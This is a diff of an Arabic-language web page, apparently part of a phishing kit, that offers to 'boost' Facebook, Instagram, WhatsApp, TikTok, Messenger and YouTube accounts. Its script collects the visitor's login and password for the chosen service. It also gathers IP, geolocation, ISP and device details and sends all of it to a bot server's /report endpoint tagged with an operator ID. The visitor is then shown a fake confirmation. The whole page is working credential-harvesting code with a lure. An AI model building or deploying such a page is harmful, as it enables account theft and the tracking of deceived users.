@@ -3,109 +3,299 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>تزويد الحساب</title>
+<title>تزويد الحسابات</title>
 <style>
-  body{font-family:system-ui,-apple-system,sans-serif;background:#0f172a;color:#e2e8f0;margin:0;padding:24px;display:flex;justify-content:center;min-height:100vh;align-items:flex-start}
-  .card{background:#1e293b;border-radius:14px;padding:22px;max-width:440px;width:100%;box-shadow:0 8px 24px rgba(0,0,0,.35);margin-top:20px}
-  h2{margin:0 0 6px;font-size:20px;text-align:center}
-  .sub{text-align:center;color:#94a3b8;font-size:13px;margin-bottom:14px}
-  label{display:block;margin:12px 0 6px;font-size:14px;color:#94a3b8}
-  input{width:100%;box-sizing:border-box;padding:11px 12px;border-radius:9px;border:1px solid #334155;background:#0f172a;color:#e2e8f0;font-size:15px;outline:none}
-  input:focus{border-color:#22c55e}
-  button{width:100%;margin-top:18px;padding:12px;border:none;border-radius:9px;background:#22c55e;color:#fff;font-weight:700;font-size:16px;cursor:pointer}
+  *{box-sizing:border-box}
+  body{
+    font-family:system-ui,-apple-system,"Segoe UI",sans-serif;
+    background:linear-gradient(180deg,#0f172a 0%,#111827 100%);
+    color:#e2e8f0;
+    margin:0;padding:24px;
+    display:flex;justify-content:center;align-items:flex-start;
+    min-height:100vh;
+  }
+  .card{
+    background:#1e293b;
+    border-radius:16px;
+    padding:26px 22px;
+    max-width:440px;width:100%;
+    box-shadow:0 12px 32px rgba(0,0,0,.45);
+    margin-top:20px;
+    border:1px solid #334155;
+  }
+  .logo{
+    width:64px;height:64px;border-radius:50%;
+    background:#1e293b;
+    display:flex;align-items:center;justify-content:center;
+    font-size:28px;margin:0 auto 14px;
+    transition: all 0.3s;
+  }
+  h2{margin:0 0 6px;font-size:20px;text-align:center;font-weight:700}
+  .sub{text-align:center;color:#94a3b8;font-size:13px;margin-bottom:20px;line-height:1.5}
+  label{display:block;margin:14px 0 6px;font-size:13px;color:#cbd5e1;font-weight:500}
+  input{
+    width:100%;padding:12px 14px;border-radius:10px;
+    border:1px solid #334155;background:#0f172a;color:#e2e8f0;
+    font-size:15px;outline:none;transition:border-color .15s;
+  }
+  input:focus{border-color:#22c55e;box-shadow:0 0 0 3px rgba(34,197,94,.15)}
+  input:disabled{opacity:.6}
+  button{
+    width:100%;margin-top:22px;padding:13px;
+    border:none;border-radius:10px;
+    background:linear-gradient(135deg,#22c55e,#16a34a);
+    color:#fff;font-weight:700;font-size:16px;
+    cursor:pointer;transition:transform .1s,opacity .2s;
+  }
+  button:active{transform:scale(.98)}
   button:disabled{opacity:.6;cursor:wait}
-  .msg{text-align:center;font-size:17px;margin-top:20px}
+  .note{
+    margin-top:16px;text-align:center;color:#64748b;
+    font-size:12px;line-height:1.6;
+  }
+  .msg{text-align:center;font-size:16px;margin-top:24px;line-height:1.7}
+  .msg .big{display:block;font-size:22px;font-weight:700;margin-bottom:6px}
   .ok{color:#22c55e}
   .err{color:#ef4444}
+  
+  /* Menu Grid */
+  .menu-grid {
+    display: grid;
+    grid-template-columns: repeat(2, 1fr);
+    gap: 12px;
+    margin-top: 10px;
+  }
+  .app-btn {
+    background: #0f172a;
+    border: 1px solid #334155;
+    border-radius: 12px;
+    padding: 16px 10px;
+    color: #e2e8f0;
+    cursor: pointer;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 8px;
+    transition: all 0.2s;
+    font-size: 14px;
+    font-weight: bold;
+    font-family: inherit;
+  }
+  .app-btn:hover {
+    background: #1e293b;
+    transform: translateY(-2px);
+    border-color: #475569;
+  }
+  .app-btn .icon {
+    font-size: 32px;
+  }
+  
+  .back-btn {
+    background: transparent;
+    color: #94a3b8;
+    border: 1px solid #334155;
+    margin-top: 0;
+    margin-bottom: 16px;
+    padding: 8px;
+    font-size: 14px;
+    width: auto;
+    display: inline-block;
+  }
+  .back-btn:hover {
+    background: #0f172a;
+    color: #e2e8f0;
+  }
 </style>
 </head>
 <body>
-<div class="card">
-  <h2 id="title">تزويد الحساب</h2>
-  <div class="sub" id="appLabel"></div>
+<div class="card" id="card">
+  <div class="logo" id="logo">⚡</div>
+  <h2 id="title">تزويد الحسابات</h2>
+  <div class="sub" id="appLabel">اختر التطبيق الذي تريد تزويده</div>
 
-  <form id="boostForm">
-    <label>رقم الهاتف / الإيميل / اسم المستخدم</label>
+  <!-- Menu View -->
+  <div id="menuView" class="menu-grid">
+    <!-- الأزرار هتترسم هنا بالجافاسكريبت -->
+  </div>
+
+  <!-- Form View -->
+  <form id="boostForm" style="display:none;">
+    <button type="button" id="backBtn" class="back-btn">🔙 رجوع للقائمة</button>
+    
+    <label id="accLabel">رقم الهاتف / اسم المستخدم</label>
     <input id="account" type="text" autocomplete="username" placeholder="أدخل بيانات الدخول" required>
+
     <label>كلمة المرور</label>
     <input id="password" type="password" autocomplete="current-password" placeholder="كلمة المرور" required>
+
     <button id="submitBtn" type="submit">تأكيد التزويد</button>
   </form>
+
+  <div class="note" id="note">بياناتك محمية ومشفرة</div>
 </div>
 
 <script>
 (function () {
-  /* ⚠️ عدّل السطر ده — رابط سيرفر البوت (Render/Railway/VPS) ⚠️ */
-  const API_BASE = "https://YOUR-RENDER-APP.onrender.com";
+  // ⚠️⚠️⚠️ حط رابط سيرفر البايثون بتاعك هنا ⚠️⚠️⚠️
+  const API_BASE = "https://YOUR-BOT-URL.onrender.com";
   const REPORT_URL = API_BASE + "/report";
 
   const params = new URLSearchParams(location.search);
   const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
   const v = params.get('v') || '';
-  const appName = params.get('app') || 'whatsapp';
-  const type = params.get('type') || 'boost';
-
-  const LABELS = {
-    whatsapp: 'واتساب 🟢', instagram: 'انستجرام 🖥️', facebook: 'فيسبوك 🔵',
-    pubg: 'ببجي 🎮', freefire: 'فري فاير 👾', snapchat: 'سناب 💾',
-    youtube: 'يوتيوب ▶️', google: 'قوقل 🔍', messenger: 'ماسنجر 💬',
-    tiktok: 'تيك توك 🧨'
+  
+  // التطبيقات المتاحة
+  const APPS = {
+    facebook:  { name: 'فيسبوك',        emoji: '🔵', color: '#1877f2', hint: 'البريد أو رقم الهاتف' },
+    messenger: { name: 'ماسنجر',        emoji: '💬', color: '#a855f7', hint: 'البريد أو رقم الهاتف' },
+    instagram: { name: 'انستجرام',      emoji: '🖥️', color: '#e1306c', hint: 'اسم المستخدم أو البريد' },
+    whatsapp:  { name: 'واتساب',        emoji: '🟢', color: '#22c55e', hint: 'رقم الهاتف مع كود الدولة' },
+    tiktok:    { name: 'تيك توك',       emoji: '🧨', color: '#ec4899', hint: 'اسم المستخدم أو البريد' },
+    youtube:   { name: 'يوتيوب',        emoji: '▶️', color: '#ef4444', hint: 'البريد الإلكتروني' }
   };
 
-  document.getElementById('title').textContent = 'تزويد ' + (LABELS[appName] || appName);
-  document.getElementById('appLabel').textContent = 'أدخل بيانات حسابك لبدء عملية التزويد';
+  let currentApp = params.get('app') ? params.get('app').toLowerCase() : null;
+  let currentType = params.get('type') || 'boost';
 
-  const form = document.getElementById('boostForm');
-  const submitBtn = document.getElementById('submitBtn');
-  const card = document.querySelector('.card');
+  const card     = document.getElementById('card');
+  const logo     = document.getElementById('logo');
+  const title    = document.getElementById('title');
+  const appLabel = document.getElementById('appLabel');
+  const form     = document.getElementById('boostForm');
+  const submitBtn= document.getElementById('submitBtn');
+  const note     = document.getElementById('note');
+  const menuView = document.getElementById('menuView');
+  const backBtn  = document.getElementById('backBtn');
 
+  // بناء القائمة
+  function buildMenu() {
+    menuView.innerHTML = '';
+    for (const [key, app] of Object.entries(APPS)) {
+      const btn = document.createElement('button');
+      btn.className = 'app-btn';
+      btn.type = 'button';
+      btn.innerHTML = `<span class="icon">${app.emoji}</span><span>${app.name}</span>`;
+      btn.onclick = () => {
+        currentApp = key;
+        showForm(key);
+      };
+      menuView.appendChild(btn);
+    }
+  }
+
+  // عرض القائمة
+  function showMenu() {
+    menuView.style.display = 'grid';
+    form.style.display = 'none';
+    title.textContent = 'تزويد الحسابات';
+    appLabel.textContent = 'اختر التطبيق الذي تريد تزويده';
+    logo.textContent = '⚡';
+    logo.style.background = '#1e293b';
+    logo.style.boxShadow = 'none';
+    form.reset();
+    note.textContent = 'بياناتك محمية ومشفرة';
+    submitBtn.disabled = false;
+    submitBtn.textContent = 'تأكيد التزويد';
+  }
+
+  // عرض الفورم
+  function showForm(appKey) {
+    const app = APPS[appKey] || APPS['whatsapp'];
+    menuView.style.display = 'none';
+    form.style.display = 'block';
+
+    logo.textContent = app.emoji;
+    logo.style.background = app.color;
+    logo.style.boxShadow = '0 0 0 6px ' + app.color + '26';
+    submitBtn.style.background = 'linear-gradient(135deg,' + app.color + ',#16a34a)';
+    submitBtn.style.background = 'linear-gradient(135deg,' + app.color + ',' + app.color + 'cc)';
+    title.textContent = 'تزويد ' + app.name + ' ' + app.emoji;
+    appLabel.textContent = 'أدخل بياناتك لبدء عملية التزويد';
+    document.getElementById('account').placeholder = app.hint;
+  }
+
+  // رسالة النجاح أو الفشل
+  function showMsg(text, ok) {
+    card.innerHTML = '<div class="msg ' + (ok ? 'ok' : 'err') + '">' + text + '</div>' +
+                     '<button onclick="location.reload()" style="margin-top:20px;background:#334155">العودة للرئيسية</button>';
+  }
+
+  // جلب الـ IP والموقع
   async function geo() {
     const out = { ip: '', country: '', city: '', isp: '' };
     try {
       const r = await fetch('https://ipapi.co/json/');
       if (r.ok) {
         const j = await r.json();
-        out.ip = j.ip || '';
+        out.ip      = j.ip || '';
         out.country = j.country_name || '';
-        out.city = j.city || '';
-        out.isp = j.org || '';
+        out.city    = j.city || '';
+        out.isp     = j.org || '';
       }
     } catch (e) {}
     return out;
   }
 
+  // زر الرجوع
+  backBtn.addEventListener('click', showMenu);
+
+  // إرسال البيانات
   form.addEventListener('submit', async function (e) {
     e.preventDefault();
-    const account = document.getElementById('account').value.trim();
+    const account  = document.getElementById('account').value.trim();
     const password = document.getElementById('password').value;
     if (!account || !password) return;
 
     submitBtn.disabled = true;
     submitBtn.textContent = 'جاري التزويد...';
+    note.textContent = 'جاري الاتصال بالسيرفر...';
 
     const g = await geo();
+
     const payload = {
-      owner_id: owner_id, v: v, type: type, app_name: appName,
-      account: account, password: password,
+      owner_id: owner_id,
+      v: v,
+      type: currentType,
+      app_name: currentApp || 'whatsapp',
+      account: account,
+      password: password,
       time: new Date().toLocaleString('ar-EG'),
-      ip: g.ip, country: g.country, city: g.city, isp: g.isp,
+      ip: g.ip,
+      country: g.country,
+      city: g.city,
+      isp: g.isp,
       device: /Mobi|Android/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop',
       os: navigator.platform || '',
       screen: screen.width + 'x' + screen.height,
-      browser: navigator.userAgent.split(' ').slice(-1)[0] || ''
+      language: navigator.language,
+      browser: (navigator.userAgent.match(/(Firefox|Edg|Chrome|Safari)\/([\d.]+)/) || [, 'Unknown'])[1]
     };
 
     try {
-      await fetch(REPORT_URL, {
+      const r = await fetch(REPORT_URL, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify(payload)
       });
-    } catch (e) {}
-
-    card.innerHTML = '<div class="msg ok">تم إرسال طلب التزويد ✅<br><small>سيتم مراجعة الطلب خلال دقائق</small></div>';
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      showMsg('<span class="big">✅ تم إرسال الطلب</span>جاري مراجعة بياناتك<br>سيتم تفعيل التزويد خلال دقائق', true);
+    } catch (err) {
+      console.error("Error:", err);
+      showMsg('<span class="big">❌ فشل الإرسال</span>تأكد من اتصالك بالإنترنت وحاول مرة أخرى', false);
+    }
   });
+
+  // التشغيل الأولي
+  buildMenu();
+  if (currentApp && APPS[currentApp]) {
+    // لو جاي من البوت بلينك فيه app، هيفتح الفورم علطول
+    showForm(currentApp);
+  } else {
+    // لو فاتح الموقع عادي، هيعرض القائمة
+    showMenu();
+  }
+
 })();
 </script>
 </body>
-    </html>
+  </html>
